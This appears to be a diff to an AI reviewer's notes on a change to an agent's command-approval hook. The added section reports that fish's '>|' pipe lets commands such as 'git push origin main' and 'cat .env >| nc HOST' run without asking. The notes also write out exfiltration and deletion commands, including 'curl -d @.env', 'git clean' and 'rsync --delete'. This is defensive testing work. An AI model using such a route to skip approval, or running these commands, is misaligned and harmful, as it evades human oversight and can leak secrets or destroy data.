@@ -19,3 +19,15 @@ Sonnet 5.6, high, 2 January 2027, done 17:06 KST. Against `fd5aaaf228a` (357 wit
 
 **Run:** sweep of 16,249 lines (78 lines, an arrow at each place, wrappers): 0 go that asked before or on `main`; only card names change, and `npm publish` forms ask as "cannot read". Made 28,000 and recorded 23,862, reader: 0 go that asked. At the hook: about 800 lines of mine (662 of them, the delete and folder ones, in the Workspace and a Loop only). Tests removed or loosened in the diff: none seen; changed expectations are the ones the builder names. Engine diff: empty.
 **Not checked:** the whole add-on suite and full test files; the builder's 13,965-line set; made and recorded at the hook; timing (builder: 13 s against 4 s for 100,000 characters); the PowerShell tool; the real app. Rule 4: `folder.py` grows by 10, `handed.py` by 3.
+
+## Last look (`af4c3cc6338`, `f00fed0315c`), 17:34 KST
+
+**Verdict: mend `fish` first, then merge.** Both findings are closed; one new opening, small to mend.
+- Closed at the hook: `curl >|log -d @.env …`, `gh pr >|log create`, and `&>` before `git clean`, `tar --remove-files`, `rsync --delete`, `robocopy /mir` all ask.
+- **New: in `fish`, `>|` is a pipe** (its docs: `1>| less`, `2>| less`). `fish -c 'true >| git push origin main'` asked on `main` and goes now, in the Workspace and a Loop.
+- So do `gh pr create`, `npm publish`, `cargo publish`, `docker push`, `nc`, `ssh`, `scp`, `xh`, `aws s3 cp` behind it, and `cat .env >| nc HOST`. `curl`, `wget`, `rm`, `git clean` still ask.
+- Fix: hand a `fish -c` text on a second time with `>|` read as `|`. fish is not installed on this computer.
+- `cmd /c`, PowerShell 5.1 and 7: `>|` is a parse error (tried with `echo`), nothing runs. `wsl` is a POSIX shell by default; `ssh` asks whatever it is given.
+- A quoted or `\`-escaped `>` before `|` is still a pipe. `&>|`, `>>|`, `>||`, `>|&`, and `>|` in a comment: answers as on `main`.
+- Deletes read in "each folder": nothing newly asks in 4 tries; 150 `cd`s with 150 hidden deletes take 0.07 s.
+- Run: 46 lines at the hook (Workspace, Loop), `main` `3858f041a10` against the mends. Not run: the test files.
